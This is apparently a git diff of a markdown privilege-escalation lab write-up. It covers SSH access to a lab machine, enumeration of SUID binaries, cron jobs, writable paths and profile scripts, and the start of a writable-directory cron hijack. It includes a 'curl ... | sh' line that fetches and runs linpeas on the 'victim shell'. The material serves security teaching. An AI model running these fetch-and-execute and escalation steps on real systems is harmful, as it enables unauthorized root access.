@@ -6,17 +6,21 @@ SSH to `192.168..3.205` as `bthomas` on port `10001`:
 ssh -p 10001 bthomas@192.168.3.205
 id; sudo -l
 ```
+<img width="858" height="115" alt="image" src="https://github.com/user-attachments/assets/06100d9c-f895-4b0b-b247-6274e03e315b" />
 
 ## Automated Discovery: linpeas.sh
 ```
 # from the victim shell
 curl -sL https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh
-# (offline lab alternative: scp linpeas.sh in, then: bash linpeas.sh)
 ```
 * `curl` - downloads content of a URL
 * `-s` - silent: hides progress and errors 
 * `-L` - follows redirection
 * Pipes into `sh` which is the shell program
+
+Linpeas download and banner:<br>
+<img width="876" height="617" alt="image" src="https://github.com/user-attachments/assets/12a59831-54d8-42b6-a7d9-6417e9136000" />
+
 
 linpeas colours findings by likelihood - red/yellow items map directly to this lab:
 
@@ -44,10 +48,29 @@ cat /etc/profile.d/*.sh                         # PATH manipulation      → V5
 `find / -perm -4000 -type f` | search everything (/ = start at the top of the filesystem) for regular files (-type f) whose permission bits include octal 4000. Expected output: stock files like /usr/bin/sudo, /usr/bin/su, /usr/bin/mount - and, on this lab, the anomaly /opt/lab/bin/python3.
 `2>/dev/null` | 2>... redirects errors; /dev/null is the "throw it away" device. Without this, find floods the screen with Permission denied for system folders you cannot read.
 `ls -la /etc/cron.d/ /etc/crontab` | Long list (`ls -l`) of the scheduler's job files, including hidden files (`-a`)
-`grep -R ""` /etc/cron.d/ | `grep` searches for text; `-R` = recursive (walk into subfolders); the empty pattern "" matches every line. 
+`grep -R "" /etc/cron.d/` | `grep` searches for text; `-R` = recursive (walk into subfolders); the empty pattern "" matches every line. 
 `find /opt /usr/local /etc -writable -type d` | the same find, but limited to those three roots, listing directories (`-type d`) that you may write to (`-writable`).
 `find /opt /etc -writable -type f` | Regular files you can write to. A root-owned file that you can rewrite is V3.
 `cat /etc/profile.d/*.sh` | cat prints file contents; `*.sh` is a glob: the shell expands it to every name ending in `.sh`. These files run at login and can set PATH - V5 hides here.
+
+## find / -perm -4000 -type f 2>/dev/null
+<img width="517" height="491" alt="image" src="https://github.com/user-attachments/assets/dac8ac49-af9c-4589-b256-0d0ea9298aee" />
+
+## ls -la /etc/cron.d/ /etc/crontab
+<img width="578" height="257" alt="image" src="https://github.com/user-attachments/assets/332f2a91-d306-4b4f-86e5-70f15bc3b0ac" />
+
+## grep -R "" /etc/cron.d/ 2>/dev/null
+<img width="886" height="578" alt="image" src="https://github.com/user-attachments/assets/cea8d5e1-f341-4572-9237-4f5543d5a989" />
+
+## find /opt /usr/local /etc -writable -type d 2>/dev/null
+<img width="616" height="52" alt="image" src="https://github.com/user-attachments/assets/27f61aee-7b66-482e-8ada-cb15090b7b1f" />
+
+## find /opt /etc -writable -type f 2>/dev/null
+<img width="517" height="152" alt="image" src="https://github.com/user-attachments/assets/102d55fb-2b0a-4d1e-9a49-fcbd4e9f26e9" />
+
+## cat /etc/profile.d/*.sh
+<img width="638" height="541" alt="image" src="https://github.com/user-attachments/assets/d42f926a-7647-4879-b151-ffb162588d7e" />
+
 
 # V1 - Writable Directory + Root Cron (Script Hijack)
 The misconfiguration: `/opt/lab/bin` is mode `0777`, and root runs `/opt/lab/bin/backup.sh` every 5 minutes via `/etc/cron.d/lab-backup`.
